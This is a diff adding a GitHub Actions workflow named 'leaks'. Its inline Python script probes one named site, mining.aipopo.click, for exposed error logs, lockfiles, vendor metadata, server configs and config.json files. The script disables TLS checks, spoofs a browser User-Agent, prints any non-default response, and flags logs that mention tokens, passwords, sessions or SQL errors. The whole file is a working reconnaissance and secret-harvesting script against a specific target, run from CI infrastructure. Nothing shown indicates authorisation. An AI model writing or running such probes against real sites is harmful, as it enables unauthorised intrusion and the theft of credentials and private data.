@@ -1,0 +1,35 @@
+name: leaks
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: inspect backend logs, composer metadata, and config artifacts
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,time,re
+          urllib3.disable_warnings(); B='https://mining.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          paths=[
+            '/composer.json','/composer.lock','/package.json','/pnpm-lock.yaml','/yarn.lock',
+            '/vendor/composer/installed.json','/vendor/autoload.php','/README.md','/readme.md',
+            '/admin/error_log','/admin/error.log','/admin/log.txt','/admin/logs/error.log',
+            '/backend/admin/error_log','/backend/admin/error.log','/backend/admin/log.txt',
+            '/backend/error_log','/backend/error.log','/error_log','/error.log',
+            '/api/error_log','/api/error.log','/api/log.txt','/admin/api/log.txt',
+            '/admin/composer.json','/backend/admin/composer.json','/backend/composer.json',
+            '/admin/README.md','/backend/admin/README.md','/backend/README.md',
+            '/admin/.htaccess','/admin/nginx.conf','/admin/web.config','/.well-known/security.txt',
+            '/robots.txt','/sitemap.xml','/manifest.json','/config.json','/admin/config.json'
+          ]
+          for p in paths:
+            try:
+              r=s.get(B+p,timeout=12,allow_redirects=False)
+              if not (r.status_code==404 and len(r.content)==138) and not (r.status_code==200 and len(r.content)==5075):
+                print('LEAK',p,r.status_code,len(r.content),r.headers.get('content-type'),r.headers.get('last-modified'),repr(r.text[:5000]),flush=True)
+                low=(p+' '+r.text[:200000]).lower()
+                if 'log' in p and any(x in low for x in ['admin','session','token','password','mysql','pdo','sqlstate']): print('LOGMATCH',p,flush=True)
+            except Exception as e: print('ERR',p,repr(e),flush=True)
+            time.sleep(0.12)
+          PY
